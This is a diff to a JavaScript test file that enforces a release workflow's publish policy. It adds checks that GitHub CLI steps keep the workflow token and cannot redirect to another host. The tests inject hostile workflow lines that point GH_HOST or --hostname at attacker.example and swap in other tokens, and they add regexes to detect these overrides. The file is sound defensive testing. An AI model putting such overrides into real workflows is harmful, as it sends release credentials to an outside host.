@@ -343,6 +343,40 @@ function assertPublishGhApiPolicy(job) {
   );
 }
 
+function assertPublishGhEnvironmentPolicy(job) {
+  const tokenBindings =
+    job.match(/^\s+GH_TOKEN: \$\{\{ github\.token \}\}$/gmu) ?? [];
+  assert.equal(
+    tokenBindings.length,
+    3,
+    "each gh-using publish step must bind only the workflow token",
+  );
+  assert.equal(
+    job.match(/\bGH_TOKEN\b/gu)?.length ?? 0,
+    tokenBindings.length,
+    "publish must not override or reference GH_TOKEN outside fixed step env bindings",
+  );
+  assert.doesNotMatch(
+    job,
+    /\b(?:GH_HOST|GH_ENTERPRISE_TOKEN)\b/u,
+    "publish must not override the GitHub CLI host or enterprise token",
+  );
+
+  for (const block of workflowRunBlocks(job)) {
+    const normalized = block.replace(/\\\r?\n/gu, " ");
+    assert.doesNotMatch(
+      normalized,
+      /(?:^|[\s;|&()])(?:GH_HOST|GH_ENTERPRISE_TOKEN|GH_TOKEN)=/u,
+      "publish commands must not override GitHub CLI environment variables",
+    );
+    assert.doesNotMatch(
+      normalized,
+      /\bgh\b[^\n;|&]*(?:--hostname(?:=|\s)|(?:^|\s)-H(?:=|\s))/u,
+      "publish gh commands must not override the GitHub host",
+    );
+  }
+}
+
 function injectIntoFirstPublishRun(source, command) {
   const publishOffset = source.indexOf("\n  publish:\n");
   assert.notEqual(publishOffset, -1);
@@ -351,6 +385,15 @@ function injectIntoFirstPublishRun(source, command) {
   assert.notEqual(markerOffset, -1);
   const insertAt = markerOffset + marker.length;
   return `${source.slice(0, insertAt)}${command}${source.slice(insertAt)}`;
+}
+
+function replaceInPublish(source, target, replacement) {
+  const publishOffset = source.indexOf("\n  publish:\n");
+  assert.notEqual(publishOffset, -1);
+  const publish = source.slice(publishOffset);
+  const mutation = publish.replace(target, replacement);
+  assert.notEqual(mutation, publish, `missing publish fixture: ${target}`);
+  return `${source.slice(0, publishOffset)}${mutation}`;
 }
 
 export function assertCiPolicy(source) {
@@ -412,6 +455,7 @@ export function assertReleasePolicy(source) {
   assert.doesNotMatch(publish, /actions\/checkout/);
   assertPublishRunIsolation(publish);
   assertPublishGhApiPolicy(publish);
+  assertPublishGhEnvironmentPolicy(publish);
   assert.doesNotMatch(publish, /OPENPAGE_INSTALLER_ASSET[^\n]*\s--/);
   assert.match(publish, /release already exists|already exists; refusing/);
   assert.match(publish, /-F draft=true/);
@@ -690,6 +734,43 @@ test("publish gh api stays on the current repository draft and deletes only in c
     injectIntoFirstPublishRun(
       source,
       '          gh api --method DELETE "repos/$REPOSITORY/releases/$RELEASE_ID"\n',
+    ),
+  ]) {
+    assert.notEqual(mutation, source);
+    assert.throws(() => assertReleasePolicy(mutation));
+  }
+});
+
+test("publish gh commands cannot override the workflow host or token", async () => {
+  const source = await readFile(
+    path.join(root, ".github/workflows/release.yml"),
+    "utf8",
+  );
+  const apiRoute = '"repos/$REPOSITORY/releases/$RELEASE_ID/assets"';
+  for (const mutation of [
+    injectIntoFirstPublishRun(
+      source,
+      '          GH_HOST=attacker.example gh release view "$RELEASE_TAG" --repo "$REPOSITORY"\n',
+    ),
+    injectIntoFirstPublishRun(
+      source,
+      '          GH_ENTERPRISE_TOKEN=attacker gh release view "$RELEASE_TAG" --repo "$REPOSITORY"\n',
+    ),
+    injectIntoFirstPublishRun(
+      source,
+      '          GH_TOKEN=attacker gh release view "$RELEASE_TAG" --repo "$REPOSITORY"\n',
+    ),
+    source.replace(apiRoute, `--hostname attacker.example ${apiRoute}`),
+    source.replace(apiRoute, `-H attacker.example ${apiRoute}`),
+    replaceInPublish(
+      source,
+      "GH_TOKEN: ${{ github.token }}",
+      "GH_TOKEN: ${{ secrets.RELEASE_TOKEN }}",
+    ),
+    replaceInPublish(
+      source,
+      "GH_TOKEN: ${{ github.token }}",
+      "GH_TOKEN: ${{ github.token }}\n          GH_HOST: attacker.example",
     ),
   ]) {
     assert.notEqual(mutation, source);
